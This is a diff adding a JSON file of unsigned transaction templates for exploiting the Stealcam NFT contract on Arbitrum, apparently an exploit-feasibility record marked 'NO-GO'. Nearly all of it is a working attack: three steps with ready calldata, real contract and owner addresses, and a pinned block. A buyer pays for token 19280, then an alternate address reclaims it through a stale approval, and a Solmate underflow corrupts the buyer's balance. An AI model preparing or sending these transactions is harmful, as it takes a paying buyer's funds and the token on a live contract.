@@ -1,0 +1,46 @@
+{
+  "chain_id": 42161,
+  "pinned_block": 537939499,
+  "note": "EX-328 NO-GO. Unsigned transaction templates only. Never put a private key in this file. Step 1 must be sent by the current owner of tokenId; step 2 is the victim buyer's steal(); step 3 is the alt reclaim transferFrom() after the buyer tx. The sender must not broadcast unless they understand the victim-buyer dependency.",
+  "contracts": {
+    "Stealcam": "0x2F60c9Cee6450a8090E17a79E3dd2615a1c419EB",
+    "Creator_token_19280": "0x91eD722E42D3BF37786cE3F583fa8F26caf7B213",
+    "Current_owner_token_19280": "0xb146a64D0650A195dBFf4aF35e0753A2400a4F83"
+  },
+  "token_id": 19280,
+  "previous_steal_price_wei": "109181765377272086",
+  "min_steal_wei": "121099941914999294",
+  "expected_seller_receipt_wei": "114544944819249329",
+  "transactions": [
+    {
+      "step": 1,
+      "name": "seller approve alt",
+      "from": "<current owner EOA; not the user unless you own the token>",
+      "to": "0x2F60c9Cee6450a8090E17a79E3dd2615a1c419EB",
+      "value_wei": "0",
+      "calldata": "0x095ea7b3<ALT_ADDRESS_32B_PADDED>0000000000000000000000000000000000000000000000000000000000004b50",
+      "abi": "approve(address,uint256)",
+      "note": "approve(alt, 19280). Only the token owner can call; current live owner is 0xb146..., so a fresh user must first acquire the token."
+    },
+    {
+      "step": 2,
+      "name": "victim buyer steal",
+      "from": "<victim buyer; separate party>",
+      "to": "0x2F60c9Cee6450a8090E17a79E3dd2615a1c419EB",
+      "value_wei": "121099941914999294",
+      "calldata": "0x9bcf5f0c0000000000000000000000000000000000000000000000000000000000004b50",
+      "abi": "steal(uint256)",
+      "note": "Requires a victim to voluntarily submit this payment; no permissionless way to force it. Steal does not clear getApproved."
+    },
+    {
+      "step": 3,
+      "name": "alt reclaims NFT via stale approval",
+      "from": "<alt address>",
+      "to": "0x2F60c9Cee6450a8090E17a79E3dd2615a1c419EB",
+      "value_wei": "0",
+      "calldata": "0x23b872dd<BUYER_32B_PADDED><ALT_32B_PADDED>0000000000000000000000000000000000000000000000000000000000004b50",
+      "abi": "transferFrom(address,address,uint256)",
+      "note": "Passes because msg.sender == getApproved[id] and buyer balanceOf is 0; Solmate unchecked underflow sets buyer balanceOf to uint256.max."
+    }
+  ]
+}
